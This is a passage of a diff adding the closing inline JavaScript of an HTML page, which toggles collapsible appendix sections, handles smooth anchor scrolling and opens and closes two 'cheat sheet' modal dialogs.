+    document.querySelectorAll('.appendix-header').forEach(header => {
+        header.addEventListener('click', function() {
+            const parent = this.parentElement;
+            parent.classList.toggle('open');
+        });
+    });
+
+    // Smooth scroll
+    document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+        anchor.addEventListener('click', function(e) {
+            if (this.getAttribute('href') === '#') {
+                e.preventDefault();
+                window.scrollTo({ top: 0, behavior: 'smooth' });
+                return;
+            }
+            const target = document.querySelector(this.getAttribute('href'));
+            if (target) {
+                e.preventDefault();
+                target.scrollIntoView({ behavior: 'smooth' });
+                if (target.classList && target.classList.contains('appendix')) {
+                    target.classList.add('open');
+                }
+            }
+        });
+    });
+
+    // Target Cheat Sheet Modal
+    const targetModal = document.getElementById('targetCheatModal');
+    const generalModal = document.getElementById('generalCheatModal');
+    const targetBtn = document.getElementById('targetCheatBtn');
+    const generalBtn = document.getElementById('generalCheatBtn');
+    const closeTargetBtn = document.getElementById('closeTargetBtn');
+    const closeGeneralBtn = document.getElementById('closeGeneralBtn');
+
+    targetBtn.onclick = function() {
+        targetModal.style.display = 'block';
+    }
+    generalBtn.onclick = function() {
+        generalModal.style.display = 'block';
+    }
+    closeTargetBtn.onclick = function() {
+        targetModal.style.display = 'none';
+    }
+    closeGeneralBtn.onclick = function() {
+        generalModal.style.display = 'none';
+    }
+    window.onclick = function(event) {
+        if (event.target == targetModal) targetModal.style.display = 'none';
+        if (event.target == generalModal) generalModal.style.display = 'none';
+    }
+    document.addEventListener('keydown', function(e) {
+        if (e.key === 'Escape') {
+            targetModal.style.display = 'none';
+            generalModal.style.display = 'none';
+        }
+    });
+</script>
+</body>
+</html>
